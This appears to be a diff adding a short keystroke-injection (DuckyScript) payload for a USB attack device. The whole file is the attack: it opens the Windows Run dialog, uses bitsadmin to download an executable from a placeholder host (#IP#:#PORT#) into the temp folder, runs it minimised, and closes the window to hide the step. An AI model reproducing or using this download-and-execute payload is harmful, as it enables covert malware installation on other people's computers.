@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c bitsadmin /transfer j /download /priority high http://#IP#:#PORT#/a.exe %TEMP%\a.exe &
+STRING  start /min %TEMP%\a.exe
+ENTER
+ALT f4
